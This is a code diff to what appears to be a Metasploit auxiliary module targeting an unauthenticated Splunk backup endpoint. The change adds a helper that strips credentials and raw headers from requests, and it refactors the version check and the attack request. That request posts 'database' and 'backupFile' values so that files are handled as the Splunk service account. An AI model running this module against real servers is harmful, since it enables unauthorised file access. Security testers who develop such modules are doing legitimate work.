@@ -60,9 +60,17 @@ class MetasploitModule < Msf::Auxiliary
     )
 
     # The recovery endpoints need no credentials; leaving these registered would
-    # let the HTTP client retry a 401 challenge with user-supplied credentials and
-    # turn an authenticated response into a misleading check result.
-    deregister_options('HttpUsername', 'HttpPassword')
+    # let the HTTP client retry a 401 challenge with user-supplied credentials or
+    # append a framework-wide raw-headers file to our requests.
+    deregister_options('HttpUsername', 'HttpPassword', 'HttpRawHeaders')
+  end
+
+  # Send a request with authentication negotiation explicitly disabled and any
+  # inherited raw headers cleared, so credential material configured for other
+  # services is never disclosed to the target.
+  def send_unauthenticated(opts)
+    datastore['HttpRawHeaders'] = nil
+    send_request_cgi(opts.merge('username' => nil, 'password' => nil, 'preferred_auth' => 'None'))
   end
 
   def backup_uri
@@ -72,8 +80,7 @@ class MetasploitModule < Msf::Auxiliary
   def check
     # Identify the product first: a generic HTTP 400 or catch-all 200 from an
     # unrelated server must not be reported as a vulnerable Splunk instance.
-    res = send_request_cgi('method' => 'GET', 'uri' => normalize_uri(target_uri.path, 'en-US', 'account', 'login'),
-                           'username' => nil, 'password' => nil, 'preferred_auth' => 'None')
+    res = send_unauthenticated('method' => 'GET', 'uri' => normalize_uri(target_uri.path, 'en-US', 'account', 'login'))
     return Exploit::CheckCode::Unknown('Connection failed') unless res
 
     splunk = res.body.to_s.include?('Splunk') || res.headers.to_s.include?('Splunk')
@@ -82,16 +89,11 @@ class MetasploitModule < Msf::Auxiliary
     # A malformed request distinguishes a reachable, unauthenticated endpoint
     # (HTTP 400) from a patched one that requires authentication (401/403).
     # The fixed-version behavior has not been verified against a patched build.
-    res = send_request_cgi({
+    res = send_unauthenticated({
       'method' => 'POST',
       'uri' => backup_uri,
       'ctype' => 'application/json',
       'authorization' => basic_auth('', ''),
-      # Explicitly disable authentication negotiation: framework-wide
-      # HttpUsername/HttpPassword values must not be retried on a challenge.
-      'username' => nil,
-      'password' => nil,
-      'preferred_auth' => 'None',
       'data' => '{}'
     })
 
@@ -137,14 +139,11 @@ class MetasploitModule < Msf::Auxiliary
     action = datastore['ACTION']
     print_status("#{action} #{path} as the splunk service account (backupFile: #{backup_file})")
 
-    res = send_request_cgi({
+    res = send_unauthenticated({
       'method' => 'POST',
       'uri' => backup_uri,
       'ctype' => 'application/json',
       'authorization' => basic_auth('', ''),
-      'username' => nil,
-      'password' => nil,
-      'preferred_auth' => 'None',
       'data' => {
         'database' => database,
         'backupFile' => backup_file
